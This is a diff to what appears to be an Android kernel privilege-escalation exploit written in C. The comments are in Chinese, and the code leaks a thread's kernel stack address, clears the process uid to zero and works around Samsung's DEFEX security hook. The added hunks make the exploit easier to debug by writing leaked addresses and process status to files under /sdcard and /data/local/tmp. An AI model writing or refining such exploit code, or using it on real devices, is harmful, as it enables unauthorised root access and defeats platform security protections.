@@ -2409,6 +2409,30 @@ static void leak_own_stack(void)
     g_stack_base = best; g_e_est = best + 0x3c38;
     printf("[+] W stack: base=%#lx votes=%d waiter=%#lx\n", best, bestc, g_e_est);
     fflush(stdout);
+    {   /* ★A360: 把前 3 名候选与票数落盘（fsync），排查"泄漏选错栈" */
+        int _df = open("/sdcard/gl_leak.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        if (_df >= 0) {
+            char _db[256]; int _dl = 0, _i4, _j4;
+            _dl += snprintf(_db + _dl, sizeof _db - _dl, "chosen=%llx votes=%d nc=%d\n",
+                            (unsigned long long)best, bestc, nc);
+            for (_j4 = 0; _j4 < 3 && _j4 < nc; _j4++) {
+                int _bi = -1;
+                for (_i4 = 0; _i4 < nc; _i4++) {
+                    int _used = 0, _t5;
+                    for (_t5 = 0; _t5 < _j4; _t5++) if (cand[_t5] == cand[_i4]) _used = 1;
+                    if (_used) continue;
+                    if (_bi < 0 || cnt[_i4] > cnt[_bi]) _bi = _i4;
+                }
+                if (_bi < 0) break;
+                _dl += snprintf(_db + _dl, sizeof _db - _dl, "  #%d %llx x%d\n",
+                                _j4, (unsigned long long)cand[_bi], cnt[_bi]);
+                /* 交换到前面，避免重复统计 */
+                { unsigned long _tc = cand[_j4]; cand[_j4] = cand[_bi]; cand[_bi] = _tc;
+                  int _tn = cnt[_j4]; cnt[_j4] = cnt[_bi]; cnt[_bi] = _tn; }
+            }
+            write(_df, _db, (size_t)_dl); fsync(_df); close(_df);
+        }
+    }
 }
 
 /* ★A330: 栈泄漏交叉校验 —— 连续两次独立采样必须给出同一 base，否则重试（最多 10 轮） */
@@ -2443,7 +2467,7 @@ static void *w_thr(void *a)
             int _bf = open("/sdcard/gl_base.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
             if (_bf >= 0) { char _bb[64]; int _bl = snprintf(_bb, sizeof _bb, "base=%llx bits=%llx\n",
                     (unsigned long long)g_stack_base, (unsigned long long)(g_stack_base + 0x3cd8));
-                write(_bf, _bb, (size_t)_bl); close(_bf); }
+                write(_bf, _bb, (size_t)_bl); fsync(_bf); close(_bf); }
         }
     }
     __sync_synchronize();
@@ -2563,6 +2587,8 @@ static void *w_thr(void *a)
                             syscall(SYS_pselect6, (int)_nf, _z, _z + _sz, _z + 2 * _sz, &_tv, (void *)0);
                         free(_z); }
                 }
+                { int _lf = open("/sdcard/gl_w.txt", O_WRONLY | O_CREAT | O_APPEND, 0644);
+                  if (_lf >= 0) { const char *_m2 = "got_go,resprayed\n"; write(_lf, _m2, 19); fsync(_lf); close(_lf); } }
                 g_fx2_ok = 1; __sync_synchronize();          /* 告诉 main：uid 已清零 */
                 { int _w2; (void)_w2;
                   /* ★A343: DEFEX 挂在 defex_syscall_enter ⇒ main **不能再发任何 syscall**（连 getuid 也会爆）
@@ -2572,6 +2598,9 @@ static void *w_thr(void *a)
                     _pf = open(_pn, O_RDONLY); _pn2 = 0;
                     if (_pf >= 0) { _pn2 = (int)read(_pf, _buf, sizeof _buf - 1); close(_pf); }
                     if (_pn2 > 0) { _buf[_pn2] = 0; }
+                    { int _lf2 = open("/sdcard/gl_w.txt", O_WRONLY | O_CREAT | O_APPEND, 0644);
+                      if (_lf2 >= 0) { char _m3[256]; int _l3 = snprintf(_m3, sizeof _m3, "status_len=%d first=%s\n", _pn2, _pn2 > 0 ? _buf : "(empty)");
+                          if (_l3 > 250) _l3 = 250; write(_lf2, _m3, (size_t)_l3); fsync(_lf2); close(_lf2); } }
                     { int _fd2 = open("/data/local/tmp/fx2_uid.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
                       if (_fd2 >= 0) {
                           char *_u = strstr(_buf, "Uid:");
